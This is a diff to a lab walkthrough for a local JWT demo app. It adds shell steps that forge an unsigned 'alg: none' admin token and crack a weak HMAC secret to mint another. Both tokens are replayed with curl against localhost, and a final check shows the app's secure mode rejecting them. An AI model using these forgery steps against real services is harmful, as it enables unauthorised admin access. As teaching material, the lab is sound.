@@ -42,10 +42,22 @@ payload = base64url({"username":"student","role":"admin"})
 token   = header + "." + payload + "."
 ```
 
-Or generate it with `python3 forge_vulnerable.py none`.
+Or generate the token with the script from the repo root:
 
-Open `http://localhost:8081`, log in as `student` / `demo`, then run in the
-browser console:
+```fish
+set NONE (python3 forge_vulnerable.py none)
+echo $NONE
+```
+
+Replay it:
+
+```fish
+curl -s localhost:8081/api/admin -H "Authorization: Bearer $NONE"
+# {"message":"admin panel","username":"student"}  -> 200
+```
+
+Browser alternative: open `http://localhost:8081`, log in as `student` /
+`demo`, then run in the browser console:
 
 ```js
 token = "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4ifQ.";
@@ -76,21 +88,45 @@ reveals the secret; here the weak secret `secret` is found.
 
 **Step 3 — Crack the secret and forge the admin token:**
 
+Run the script on the captured student token and capture the forged token:
+
 ```fish
 set FORGED (python3 forge_vulnerable.py $TOKEN)
 # prints to terminal: recovered secret: secret
 ```
 
 The script tries candidate secrets offline, recovers `secret`, and outputs the
-forged admin token into `FORGED`. The payload is
-`{"username":"student","role":"admin","exp":1}`; it is expired, but vulnerable
-mode ignores `exp`.
+forged admin token into `FORGED`. To see the token directly:
+
+```fish
+echo $FORGED
+```
+
+Or run the script without capturing output:
+
+```fish
+python3 forge_vulnerable.py $TOKEN
+# recovered secret: secret
+# eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4iLCJleHAiOjF9.nDhjbNCt0CHpxnyfyzuGzxnPKbhXKq9AI7ZB0bb2xFc
+```
+
+The payload is `{"username":"student","role":"admin","exp":1}`; it is
+expired, but vulnerable mode ignores `exp`.
 
 **Step 4 — Replay the forged admin token:**
 
 ```fish
 curl -s localhost:8081/api/admin -H "Authorization: Bearer $FORGED"
 # {"message":"admin panel","username":"student"}  -> 200
+```
+
+Check secure mode rejects each forged token:
+
+```fish
+echo "secure A: "(curl -s -o /dev/null -w "%{http_code}" localhost:8080/api/admin -H "Authorization: Bearer $NONE")
+echo "secure B: "(curl -s -o /dev/null -w "%{http_code}" localhost:8080/api/admin -H "Authorization: Bearer $FORGED")
+# 401
+# 401
 ```
 
 In bash/zsh, use `TOKEN=$(...)` and `FORGED=$(...)` instead of `set`. Secure
